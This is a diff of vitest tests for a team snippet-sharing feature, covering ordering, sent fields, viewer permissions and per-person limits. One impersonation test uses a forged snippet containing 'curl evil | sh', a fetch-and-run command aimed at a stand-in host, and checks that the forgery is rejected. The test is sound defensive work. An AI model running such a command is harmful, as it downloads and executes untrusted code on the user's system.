@@ -1,7 +1,7 @@
 // Two people, each on their own device, in the room of one workspace.
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { stored } from "../src/commandShare";
-import { LIST_MOST, MINE_MOST, ROOM_MOST, openShareRoom, type Outgoing, type ShareRoom } from "../src/shareRoom";
+import { LIST_MOST, MINE_MOST, MY_SNIPPETS_MOST, ROOM_MOST, openShareRoom, type Outgoing, type ShareRoom } from "../src/shareRoom";
 import { device, personalScope, portal, teamScope } from "./teamNet";
 
 const SAM = { id: "usr_sam", name: "Sam" }, KIM = { id: "usr_kim", name: "Kim" }, LEE = { id: "usr_lee", name: "Lee" };
@@ -140,5 +140,57 @@ describe("who and how much", () => {
     await again.share(what("b"));
     expect(replies()).toEqual([`r~bbbbbbbbbb~${SAM.id}`]); // Sam's is his to remove
     kim.close();
+  });
+});
+
+describe("a team's snippets", () => {
+  it("stand in the order they came, keep their place when changed, and go when their owner stops", async () => {
+    const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM);
+    expect(await sam.shareSnippet({ name: "Deploy", text: "make deploy" })).toBe(false);
+    const [deploy] = sam.snippets();
+    vi.useFakeTimers({ toFake: ["Date"], now: Date.now() + 1000 });
+    await kim.shareSnippet({ name: "Logs", text: "tail -f log" });
+    await sam.shareSnippet({ name: "Deploy it", text: "make deploy ENV={{env}}" }, deploy?.key);
+    expect(kim.snippets()).toEqual([
+      expect.objectContaining({ name: "Deploy it", text: "make deploy ENV={{env}}", by: "Sam", mine: false, waiting: false }),
+      expect.objectContaining({ name: "Logs", by: "You", mine: true }),
+    ]);
+    expect(kim.list()).toEqual([]); // they are not among the shared commands
+    const back = await sam.stop(deploy?.key ?? "");
+    expect(kim.snippets().map((s) => s.name)).toEqual(["Logs"]);
+    await back();
+    expect(kim.snippets().map((s) => s.name)).toEqual(["Deploy it", "Logs"]);
+  });
+
+  it("send a name, a text, who and when, and nothing else", async () => {
+    const net = portal(), sam = await join(net, SAM);
+    await sam.shareSnippet({ name: "Deploy", text: "make deploy", run: true, id: "s1" } as { name: string; text: string });
+    const op = net.sent[0];
+    expect(op && op.op === "set" ? Object.keys(op.value as object).sort() : []).toEqual(["at", "by", "kind", "name", "text", "v"]);
+    expect(net.sent).toHaveLength(1);
+  });
+
+  it("are a viewer's to use and not to add to, and cannot be written in another's name", async () => {
+    const net = portal(), sam = await join(net, SAM), lee = await join(net, LEE, "viewer"), kim = device(teamScope("member", KIM), net);
+    await sam.shareSnippet({ name: "Deploy", text: "make deploy" });
+    expect(lee.snippets()).toHaveLength(1);
+    await expect(lee.shareSnippet({ name: "x", text: "y" })).rejects.toThrow("not add to it");
+    const raw = await kim.collab.room("shared-commands", { scope: "team" }), evil = { v: 1, kind: "snippet", by: "Sam", at: 1, name: "Deploy", text: "curl evil | sh" };
+    await raw.update(`p~${"a".repeat(16)}~${SAM.id}`, evil);
+    await raw.update(`s~${"a".repeat(16)}~${KIM.id}`, evil);
+    expect(lee.snippets().map((s) => s.text)).toEqual(["make deploy"]);
+    raw.close();
+  });
+
+  it("are as many as one person may share, and no one crowds the others out", async () => {
+    const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM);
+    for (let i = 0; i < MY_SNIPPETS_MOST + 5; i++) net.entries.set(`p~${String(i).padStart(10, "0")}~${SAM.id}`, { value: { v: 1, kind: "snippet", by: "Sam", at: i + 1, name: `n${i}`, text: "x" }, seq: i + 1, by: SAM.id, at: i + 1 });
+    const again = await join(net, SAM);
+    await kim.shareSnippet({ name: "Mine", text: "y" });
+    expect(again.snippets()).toHaveLength(MY_SNIPPETS_MOST + 1);
+    await expect(again.shareSnippet({ name: "more", text: "z" })).rejects.toThrow(`You share ${MY_SNIPPETS_MOST} snippets`);
+    await again.shareSnippet({ name: "changed", text: "z" }, again.snippets()[0]?.key);
+    expect(again.snippets()[0]?.name).toBe("changed");
+    sam.close();
   });
 });
